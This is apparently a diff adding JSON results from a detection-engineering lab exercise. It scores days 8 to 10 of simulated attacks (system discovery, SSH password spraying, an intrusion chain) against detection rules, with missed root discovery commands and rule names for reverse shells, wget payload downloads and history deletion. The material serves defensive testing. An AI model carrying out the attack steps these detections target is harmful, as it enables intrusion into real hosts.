+            "detection_pct": 0.0,
+            "false_positives": 2,
+            "at": 1796576902.2146225
+          }
+        }
+      ],
+      "alerts": 2,
+      "fixes_proposed": [
+        {
+          "rule": "Setuid and Setgid",
+          "proposed": false,
+          "changes": [],
+          "before": 49.0,
+          "after": 49.0
+        }
+      ],
+      "approved": 0,
+      "blind": [],
+      "progress": {
+        "solved": 14,
+        "days": [
+          {
+            "day": 1,
+            "labs": 2,
+            "train_events": 6,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 3,
+            "test_first_pct": 66.7,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 2,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 66.7,
+            "test_events": 3,
+            "test_first_pct": 100.0,
+            "test_now_pct": 100.0
+          },
+          {
+            "day": 3,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 100.0,
+            "test_events": 3,
+            "test_first_pct": 33.3,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 4,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 5,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 6,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 0.0,
+            "train_now_pct": 0.0,
+            "test_events": 2,
+            "test_first_pct": 0.0,
+            "test_now_pct": 0.0
+          },
+          {
+            "day": 7,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 0.0,
+            "train_now_pct": 0.0,
+            "test_events": 2,
+            "test_first_pct": 0.0,
+            "test_now_pct": 0.0
+          }
+        ],
+        "overall": {
+          "train": {
+            "events": 20,
+            "detected": 10,
+            "pct": 50.0
+          },
+          "test": {
+            "events": 17,
+            "detected": 9,
+            "pct": 52.9
+          }
+        }
+      }
+    },
+    {
+      "day": 8,
+      "labs": [
+        {
+          "technique": "T1082",
+          "split": "train",
+          "id": 15,
+          "lab": "D8 T1082 System information discovery (train)",
+          "day": 8,
+          "techniques": [
+            "T1082"
+          ],
+          "malicious": 2,
+          "detected": 1,
+          "detection_pct": 50.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "System Information Discovery"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/cat",
+              "CommandLine": "cat /proc/version",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576905.742072,
+          "first": {
+            "detection_pct": 50.0,
+            "false_positives": 2,
+            "at": 1796576905.742072
+          }
+        },
+        {
+          "technique": "T1082",
+          "split": "test",
+          "id": 16,
+          "lab": "D8 T1082 System information discovery (test)",
+          "day": 8,
+          "techniques": [
+            "T1082"
+          ],
+          "malicious": 2,
+          "detected": 1,
+          "detection_pct": 50.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "System Information Discovery"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/cat",
+              "CommandLine": "cat /etc/os-release",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576905.7718995,
+          "first": {
+            "detection_pct": 50.0,
+            "false_positives": 2,
+            "at": 1796576905.7718995
+          }
+        },
+        {
+          "technique": "T1110.003",
+          "split": "train",
+          "id": 17,
+          "lab": "D8 T1110.003 Password spraying over SSH (train)",
+          "day": 8,
+          "techniques": [
+            "T1110.003"
+          ],
+          "malicious": 3,
+          "detected": 0,
+          "detection_pct": 0.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [],
+          "missed": [
+            {
+              "Computer": "core-mme-02"
+            },
+            {
+              "Computer": "core-mme-02"
+            },
+            {
+              "Computer": "core-mme-02"
+            }
+          ],
+          "solved_at": 1796576933.434347,
+          "first": {
+            "detection_pct": 0.0,
+            "false_positives": 2,
+            "at": 1796576933.434347
+          }
+        },
+        {
+          "technique": "T1110.003",
+          "split": "test",
+          "id": 18,
+          "lab": "D8 T1110.003 Password spraying over SSH (test)",
+          "day": 8,
+          "techniques": [
+            "T1110.003"
+          ],
+          "malicious": 4,
+          "detected": 0,
+          "detection_pct": 0.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [],
+          "missed": [
+            {
+              "Computer": "core-mme-02"
+            },
+            {
+              "Computer": "core-mme-02"
+            },
+            {
+              "Computer": "core-mme-02"
+            },
+            {
+              "Computer": "core-mme-02"
+            }
+          ],
+          "solved_at": 1796576933.4608426,
+          "first": {
+            "detection_pct": 0.0,
+            "false_positives": 2,
+            "at": 1796576933.4608426
+          }
+        }
+      ],
+      "alerts": 4,
+      "fixes_proposed": [
+        {
+          "rule": "System Information Discovery",
+          "proposed": true,
+          "changes": [
+            "Excluded known-legitimate Image 'uptime' (9 false positive(s) on the benign corpus). Review: this trusts the process name."
+          ],
+          "before": 44.6,
+          "after": 78.5
+        }
+      ],
+      "approved": 1,
+      "blind": [
+        "T1110.003"
+      ],
+      "progress": {
+        "solved": 18,
+        "days": [
+          {
+            "day": 1,
+            "labs": 2,
+            "train_events": 6,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 3,
+            "test_first_pct": 66.7,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 2,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 66.7,
+            "test_events": 3,
+            "test_first_pct": 100.0,
+            "test_now_pct": 100.0
+          },
+          {
+            "day": 3,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 100.0,
+            "test_events": 3,
+            "test_first_pct": 33.3,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 4,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 5,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 6,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 0.0,
+            "train_now_pct": 0.0,
+            "test_events": 2,
+            "test_first_pct": 0.0,
+            "test_now_pct": 0.0
+          },
+          {
+            "day": 7,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 0.0,
+            "train_now_pct": 0.0,
+            "test_events": 2,
+            "test_first_pct": 0.0,
+            "test_now_pct": 0.0
+          },
+          {
+            "day": 8,
+            "labs": 4,
+            "train_events": 5,
+            "train_first_pct": 20.0,
+            "train_now_pct": 20.0,
+            "test_events": 6,
+            "test_first_pct": 16.7,
+            "test_now_pct": 16.7
+          }
+        ],
+        "overall": {
+          "train": {
+            "events": 25,
+            "detected": 11,
+            "pct": 44.0
+          },
+          "test": {
+            "events": 23,
+            "detected": 10,
+            "pct": 43.5
+          }
+        }
+      }
+    },
+    {
+      "day": 9,
+      "labs": [
+        {
+          "technique": "chain",
+          "split": "test",
+          "id": 19,
+          "lab": "D9 Intrusion chain on core-mme-02",
+          "day": 9,
+          "techniques": [
+            "T1059.004"
+          ],
+          "malicious": 6,
+          "detected": 5,
+          "detection_pct": 83.3,
+          "benign": 22,
+          "false_positives": 1,
+          "fp_by_rule": {
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "Curl Usage on Linux",
+            "Decode Base64 Encoded Text",
+            "Download File To Potentially Suspicious Directory Via Wget",
+            "History File Deletion",
+            "Linux Reverse Shell",
+            "Scheduled Cron Task/Job - Linux"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02"
+            }
+          ],
+          "solved_at": 1796576968.167059,
+          "first": {
+            "detection_pct": 83.3,
+            "false_positives": 1,
+            "at": 1796576968.167059
+          }
+        }
+      ],
+      "alerts": 7,
+      "fixes_proposed": [],
+      "approved": 0,
+      "blind": [],
+      "progress": {
+        "solved": 19,
+        "days": [
+          {
+            "day": 1,
+            "labs": 2,
+            "train_events": 6,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 3,
+            "test_first_pct": 66.7,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 2,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 66.7,
+            "test_events": 3,
+            "test_first_pct": 100.0,
+            "test_now_pct": 100.0
+          },
+          {
+            "day": 3,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 100.0,
+            "test_events": 3,
+            "test_first_pct": 33.3,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 4,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 5,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 6,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 0.0,
+            "train_now_pct": 0.0,
+            "test_events": 2,
+            "test_first_pct": 0.0,
+            "test_now_pct": 0.0
+          },
+          {
+            "day": 7,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 0.0,
+            "train_now_pct": 0.0,
+            "test_events": 2,
+            "test_first_pct": 0.0,
+            "test_now_pct": 0.0
+          },
+          {
+            "day": 8,
+            "labs": 4,
+            "train_events": 5,
+            "train_first_pct": 20.0,
+            "train_now_pct": 20.0,
+            "test_events": 6,
+            "test_first_pct": 16.7,
+            "test_now_pct": 16.7
+          },
+          {
+            "day": 9,
+            "labs": 1,
+            "train_events": 0,
+            "train_first_pct": null,
+            "train_now_pct": null,
+            "test_events": 6,
+            "test_first_pct": 83.3,
+            "test_now_pct": 83.3
+          }
+        ],
+        "overall": {
+          "train": {
+            "events": 25,
+            "detected": 11,
+            "pct": 44.0
+          },
+          "test": {
+            "events": 29,
+            "detected": 15,
+            "pct": 51.7
+          }
+        }
+      }
+    },
+    {
+      "day": 10,
+      "labs": [],
+      "alerts": 0,
+      "fixes_proposed": [],
+      "approved": 0,
+      "blind": [],
+      "progress": {
+        "solved": 19,
+        "days": [
+          {
+            "day": 1,
+            "labs": 2,
+            "train_events": 6,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 3,
+            "test_first_pct": 66.7,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 2,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 66.7,
+            "test_events": 3,
+            "test_first_pct": 100.0,
+            "test_now_pct": 100.0
+          },
+          {
+            "day": 3,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 100.0,
+            "test_events": 3,
+            "test_first_pct": 33.3,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 4,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 5,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 6,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 0.0,
+            "train_now_pct": 0.0,
+            "test_events": 2,
+            "test_first_pct": 0.0,
+            "test_now_pct": 0.0
+          },
+          {
+            "day": 7,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 0.0,
+            "train_now_pct": 0.0,
+            "test_events": 2,
+            "test_first_pct": 0.0,
+            "test_now_pct": 0.0
+          },
+          {
+            "day": 8,
+            "labs": 4,
+            "train_events": 5,
+            "train_first_pct": 20.0,
+            "train_now_pct": 20.0,
+            "test_events": 6,
+            "test_first_pct": 16.7,
+            "test_now_pct": 16.7
+          },
+          {
+            "day": 9,
+            "labs": 1,
+            "train_events": 0,
+            "train_first_pct": null,
+            "train_now_pct": null,
+            "test_events": 6,
+            "test_first_pct": 83.3,
+            "test_now_pct": 83.3
+          }
+        ],
+        "overall": {
+          "train": {
+            "events": 25,
+            "detected": 11,
+            "pct": 44.0
+          },
+          "test": {
+            "events": 29,
+            "detected": 15,
+            "pct": 51.7
+          }
+        }
+      }
+    }
+  ],
+  "dashboard": {
+    "alerts_open": {
+      "critical": 14,
+      "high": 12,
+      "medium": 17
+    }
+  }
+}
